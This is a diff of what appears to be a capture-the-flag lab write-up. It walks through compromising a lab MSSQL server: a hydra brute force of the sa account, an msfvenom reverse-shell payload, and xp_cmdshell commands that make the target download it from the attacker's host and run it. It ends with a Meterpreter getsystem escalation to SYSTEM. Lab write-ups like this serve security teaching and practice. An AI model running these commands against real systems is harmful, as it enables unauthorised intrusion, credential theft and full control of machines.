@@ -88,9 +88,9 @@ The objective was to identify exposed Windows services, discover the MSSQL servi
 
 Started with a full TCP port scan against the target to identify open ports and running services.
 
-```bash
 nmap -p- 10.0.0.108
-```
+
+<img width="660" height="470" alt="Screenshot 2026-11-30 210833" src="https://github.com/user-attachments/assets/110452d6-8889-4a58-beee-703cc9642492" />
 
 The scan identified several open ports:
 
@@ -122,10 +122,10 @@ Before performing authentication testing, researched the default administrative 
 
 Identified:
 
-```text
 Username: sa
 Full Form: System Administrator
-```
+
+<img width="1198" height="479" alt="Screenshot 2026-12-16 111118" src="https://github.com/user-attachments/assets/f86f4124-5cf7-486c-b49a-5e97c4cace9f" />
 
 The `sa` account is the built-in SQL Server administrative account.
 
@@ -139,20 +139,22 @@ The RockYou wordlist was used to test possible passwords for the `sa` account.
 
 Executed:
 
-```bash
 hydra -l sa -P /usr/share/wordlists/rockyou.txt 1433 -V mssql://10.0.0.108
-```
+
+<img width="1280" height="640" alt="Screenshot 2026-12-07 195723" src="https://github.com/user-attachments/assets/62f1b17b-ac2d-4133-a4cd-0dfaf35ec758" />
 
 The attack tested password combinations against the SQL Server authentication service.
+
+<img width="1026" height="626" alt="Screenshot 2026-12-07 195643" src="https://github.com/user-attachments/assets/c921c6d2-4edb-40d2-959d-c57e457040cd" />
 
 Finding:
 
 Hydra successfully identified valid credentials:
 
-```text
+
 Username: sa
 Password: Passw0rd!
-```
+
 
 The recovered credentials provided administrative authentication to the MSSQL service.
 
@@ -162,9 +164,9 @@ Used the Impacket MSSQL client to connect to the target database using the recov
 
 Executed:
 
-```bash
 impacket-mssqlclient sa:'Passw0rd!'@10.0.0.108
-```
+
+<img width="770" height="440" alt="Screenshot 2026-12-07 200318" src="https://github.com/user-attachments/assets/9af7dfe2-34f5-4a0d-812d-5c83bead42f7" />
 
 Finding:
 
@@ -181,9 +183,7 @@ After authentication, investigated the available databases.
 
 Executed:
 
-```sql
 SELECT name FROM sys.databases;
-```
 
 The database enumeration identified:
 
@@ -204,9 +204,9 @@ To obtain operating system access through the SQL Server service, prepared a Win
 
 Used MSFvenom to generate the payload:
 
-```bash
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.0.0.71 LPORT=9999 -f exe -o wi.exe
-```
+
+<img width="1334" height="394" alt="Screenshot 2026-12-08 195154" src="https://github.com/user-attachments/assets/65dbabab-a268-4455-8a62-f53eedc9b789" />
 
 Payload information:
 
@@ -220,9 +220,7 @@ Payload information:
 
 The generated executable was saved as:
 
-```text
 wi.exe
-```
 
 ### 7. Payload Hosting – Python HTTP Server
 
@@ -230,15 +228,11 @@ Started a Python HTTP server on the attacking Kali machine to host the generated
 
 Executed:
 
-```bash
 python -m http.server 80
-```
 
 The HTTP server was made available at:
 
-```text
 http://10.0.0.71:80
-```
 
 The Windows target would use this server to download the generated executable.
 
@@ -250,21 +244,17 @@ Used the SQL Server `xp_cmdshell` procedure to execute Windows operating system 
 
 First, instructed the target to download the payload using Curl:
 
-```sql
 EXEC xp_cmdshell 'curl.exe -L http://10.0.0.71/wi.exe -o C:\Windows\Tasks\wi.exe';
-```
+
+<img width="1764" height="286" alt="Screenshot 2026-12-08 195208" src="https://github.com/user-attachments/assets/e1b9859f-7409-49ff-abe0-c6e2ef6c3bcc" />
 
 The executable was saved to:
 
-```text
 C:\Windows\Tasks\wi.exe
-```
 
 Next, executed the downloaded payload through `xp_cmdshell`:
 
-```sql
 EXEC xp_cmdshell 'C:\Windows\Tasks\wi.exe';
-```
 
 Finding:
 
@@ -278,39 +268,29 @@ This provided the execution mechanism required to establish remote access.
 
 Started the Metasploit Framework:
 
-```bash
 msfconsole
-```
 
 Selected the multi-handler module:
 
-```text
 use exploit/multi/handler
-```
+
+<img width="1558" height="606" alt="Screenshot 2026-12-08 205559" src="https://github.com/user-attachments/assets/051f6aff-6590-408d-9885-624f4b3ffc98" />
 
 Configured the Meterpreter reverse TCP payload:
 
-```text
 set payload windows/x64/meterpreter/reverse_tcp
-```
 
 Configured the listening address:
 
-```text
 set LHOST 10.0.0.71
-```
 
 Configured the listening port:
 
-```text
 set LPORT 4444
-```
 
 Started the listener:
 
-```text
 run
-```
 
 Finding:
 
@@ -324,15 +304,11 @@ After establishing the Meterpreter session, identified the current user context.
 
 Executed:
 
-```text
 getuid
-```
 
 Output:
 
-```text
 NT Service\MSSQL$SQLEXPRESS
-```
 
 Finding:
 
@@ -358,9 +334,7 @@ The SQL Server service account context provided an opportunity to investigate to
 
 The relevant Windows privilege was:
 
-```text
 SeImpersonatePrivilege
-```
 
 This privilege can allow a process to impersonate another security token under appropriate conditions.
 
@@ -372,17 +346,15 @@ Used Meterpreter's built-in privilege escalation functionality.
 
 Executed:
 
-```text
 getsystem
-```
+
+<img width="1546" height="598" alt="Screenshot 2026-12-08 204515" src="https://github.com/user-attachments/assets/f16adecf-45c5-437c-a904-0946761a6924" />
 
 Finding:
 
 Meterpreter successfully escalated privileges using:
 
-```text
 Technique 5 – Named Pipe Impersonation (PrintSpooler variant)
-```
 
 The privilege escalation succeeded without requiring a separate kernel exploit.
 
@@ -390,15 +362,11 @@ The privilege escalation succeeded without requiring a separate kernel exploit.
 
 Verified the current user identity after privilege escalation:
 
-```text
 getuid
-```
 
 Output:
 
-```text
 Server username: NT AUTHORITY\SYSTEM
-```
 
 Successfully obtained the highest local Windows security context.
 
@@ -410,21 +378,15 @@ This confirmed complete administrative control over the target machine.
 
 Navigated to the Administrator desktop through the Meterpreter session:
 
-```text
 cd Desktop
-```
 
 Listed the available files:
 
-```text
 ls
-```
 
 Discovered the following flag file:
 
-```text
 flag.txt.txt
-```
 
 Important observation:
 
@@ -432,23 +394,19 @@ The flag file had a double extension.
 
 The filename was:
 
-```text
 flag.txt.txt
-```
 
 ### 16. Final Flag Discovery
 
 Read the final flag using Meterpreter:
 
-```text
 cat flag.txt.txt
-```
+
+<img width="1394" height="456" alt="Screenshot 2026-12-08 204423" src="https://github.com/user-attachments/assets/1020da4b-2524-49b3-81a9-32920b78609c" />
 
 **Final Flag:**
 
-```text
 967e60f951df6fe4c036e9fca9987494
-```
 
 The final flag was successfully retrieved from the Administrator desktop.
 
